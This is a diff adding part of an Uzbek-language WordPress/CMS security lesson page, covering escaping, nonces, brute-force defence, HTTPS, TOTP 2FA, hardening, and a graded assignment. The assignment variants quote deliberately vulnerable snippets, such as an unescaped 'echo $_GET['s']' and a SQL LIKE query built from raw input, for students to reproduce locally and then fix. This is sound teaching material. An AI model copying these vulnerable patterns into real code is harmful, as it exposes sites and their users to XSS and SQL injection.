+    <details class="qa"><summary>«Kirishda tozala, chiqishda qochir» qoidasini misol bilan tushuntiring.</summary><p>Formadagi ismni saqlashdan oldin <code>sanitize_text_field()</code>, sahifada chiqarishda <code>esc_html()</code>; havola uchun <code>esc_url_raw()</code> saqlashda va <code>esc_url()</code> chiqishda.</p></details>
+    <details class="qa"><summary>CSRF nima va nonce qanday himoya qiladi?</summary><p>Kirgan foydalanuvchi brauzeri orqali uning xabarisiz so‘rov yuborish. Nonce — sayt formaga qo‘shadigan, foydalanuvchi, amal va vaqtga bog‘liq token; begona sayt uni bila olmaydi, shuning uchun <code>wp_verify_nonce()</code> soxta so‘rovni rad etadi.</p></details>
+    <details class="qa"><summary>Brute force’ga qarshi qanday choralar ko‘riladi?</summary><p>Uzun tasodifiy parol, <code>admin</code> loginidan voz kechish, urinishlarni cheklash va bloklash, CAPTCHA, 2FA, kerak bo‘lmasa XML-RPC’ni o‘chirish, WAF.</p></details>
+    <details class="qa"><summary>Saytni HTTP’dan HTTPS’ga o‘tkazish bosqichlarini sanang.</summary><p>Sertifikat (Let’s Encrypt/AutoSSL) → Settings → General’da https manzillar → 301 yo‘naltirish → aralash kontentni almashtirish → <code>FORCE_SSL_ADMIN</code>, keyinchalik HSTS.</p></details>
+    <details class="qa"><summary>TOTP asosidagi 2FA qanday ishlaydi?</summary><p>Sayt va ilova QR-kod orqali umumiy maxfiy kalitni oladi; har ikkisi joriy 30 soniyalik oraliq raqami va kalitdan HMAC orqali bir xil 6 xonali kod hisoblaydi. Parol o‘g‘irlansa ham, telefonsiz kirib bo‘lmaydi.</p></details>
+    <details class="qa"><summary>wp-config.php’dagi qaysi sozlamalar xavfsizlikni oshiradi?</summary><p><code>DISALLOW_FILE_EDIT</code>, <code>FORCE_SSL_ADMIN</code>, <code>WP_DEBUG = false</code>, noyob AUTH_KEY va SALT’lar, standart bo‘lmagan <code>$table_prefix</code>; fayl huquqlari 440/400.</p></details>
+    <details class="qa"><summary>Xavfsizlik plaginini tanlashda nimalarga e’tibor berish kerak?</summary><p>Qaysi ehtiyojlarni yopadi (WAF, skaner, login, 2FA, audit), resurs sarfi, yangilanib turishi, boshqa plaginlar bilan takrorlanmasligi; odatda bitta asosiy plagin + yengil qo‘shimchalar.</p></details>
+    <details class="qa"><summary>Joomla va Drupal’da yadro darajasida qanday xavfsizlik imkoniyatlari bor?</summary><p>Joomla 4.2+ — yadroda MFA (TOTP, WebAuthn); Drupal — login flood control, rollar va ruxsatlar; ikkalasining ham rasmiy xavfsizlik jamoasi va bildirishnomalari bor.</p></details>
+  </div>
+</section>
+
+<section class="sec" data-toc="Mustaqil ish" data-sub="Topshiriq">
+  <h2>Mustaqil ish</h2>
+  <p>Fan dasturidagi mustaqil ta’lim mavzusi: <b>«CMS xavfsizlik zaifliklari va himoya mexanizmlari (SQL injection, XSS)»</b> (6 soat).</p>
+  <ol class="num-list">
+    <li>Mahalliy o‘quv saytingizda (faqat o‘zingizniki!) variantdagi zaif kod parchasini plagin sifatida yozing, zaiflikni ko‘rsating (ekran rasmi), so‘ng uni tuzating va farqni izohlang.</li>
+    <li>Saytingiz uchun <b>xavfsizlik nazorat ro‘yxati</b>ni (kamida 12 band) tuzing va har birining holatini belgilang.</li>
+    <li>Variantdagi sayt turi uchun xavfsizlik plaginlari to‘plamini asoslang (2–3 plagin, nima uchun aynan ular).</li>
+  </ol>
+  <div class="w-variant" data-title="Individual topshiriq"><script type="application/json">
+  ["Qidiruv natijasi sahifasi: <code>echo $_GET['s']</code> — reflected XSS va uning tuzatilishi; sayt: yangiliklar portali.",
+   "Kitob qidiruvi: <code>$wpdb-&gt;get_results(\"… LIKE '%$q%'\")</code> — SQLi va <code>$wpdb-&gt;esc_like()</code> + prepare bilan tuzatish; sayt: kutubxona.",
+   "Izohlar formasi: stored XSS (esc_html va wp_kses_post farqi); sayt: blog.",
+   "Admin sozlamalar formasi nonce’siz — CSRF va tuzatish; sayt: restoran.",
+   "Bron o‘chirish havolasi (<code>?delete=ID</code>) — nonce va current_user_can bilan himoyalash; sayt: mehmonxona.",
+   "Profil maydoni (veb-sayt manzili) — <code>esc_url()</code> va javascript: sxemasi; sayt: talabalar portali.",
+   "Login sahifasi: brute force tahlili — Limit Login + 2FA sozlash va hisob-kitob (parol entropiyasi); sayt: universitet.",
+   "AJAX ishlov beruvchi (<code>wp_ajax_</code>) — nonce va huquq tekshiruvi; sayt: onlayn do‘kon savati.",
+   "Fayl yuklash formasi — fayl turini tekshirish (<code>wp_check_filetype</code>) va uploads’da PHP’ni taqiqlash; sayt: rezyume portali.",
+   "Shortcode atributi chiqishi — <code>esc_attr()</code> va reflected XSS; sayt: sayohat agentligi.",
+   "Maxsus jadvaldan hisobot — ID bo‘yicha SQLi, <code>absint</code> + prepare; sayt: klinika navbatlari.",
+   "HTTP’dan HTTPS’ga ko‘chirish rejasi: aralash kontent, 301, FORCE_SSL_ADMIN, HSTS; sayt: hokimlik axborot portali."]
+  </script></div>
+  <div class="table-wrap"><div class="cap">Baholash mezonlari (individual topshiriq)</div>
+  <table><thead><tr><th>Mezon</th><th>Ball</th></tr></thead><tbody>
+    <tr><td>Zaiflik to‘g‘ri ko‘rsatilgan va mexanizmi tushuntirilgan (faqat mahalliy saytda)</td><td>2</td></tr>
+    <tr><td>Tuzatilgan kod to‘g‘ri WordPress funksiyalaridan foydalanadi</td><td>1</td></tr>
+    <tr><td>Xavfsizlik nazorat ro‘yxati to‘liq va real holat bilan</td><td>1</td></tr>
+    <tr><td>Plaginlar to‘plami asoslangan, ziddiyatlar hisobga olingan</td><td>1</td></tr>
+  </tbody></table></div>
+</section>
+
+<section class="sec" data-toc="Xulosa" data-sub="Yakun">
+  <h2>Xulosa</h2>
+  <div class="takeaways">
+    <div><b>SQL injection</b>Qiymat SQL’ga faqat prepare() orqali; turni majburlang (absint).</div>
+    <div><b>XSS</b>Chiqishda kontekstga mos esc_html / esc_attr / esc_url; HTML kerak bo‘lsa wp_kses.</div>
+    <div><b>CSRF</b>Har formada nonce + har amalda current_user_can().</div>
+    <div><b>Brute force</b>Uzun tasodifiy parol, urinishlarni cheklash, 2FA, admin loginidan voz kechish.</div>
+    <div><b>HTTPS</b>Sertifikat, https manzillar, 301, aralash kontent, FORCE_SSL_ADMIN.</div>
+    <div><b>2FA (TOTP)</b>Umumiy kalit + vaqt → har 30 soniyada yangi kod; parol o‘g‘irlansa ham himoya.</div>
+    <div><b>Hardening</b>DISALLOW_FILE_EDIT, WP_DEBUG false, fayl huquqlari, yangilanishlar, tashqi zaxira.</div>
+    <div><b>Plaginlar</b>Bitta asosiy (Wordfence / Solid / Sucuri) + yengil qo‘shimchalar; ziddiyatlardan qoching.</div>
+  </div>
+</section>
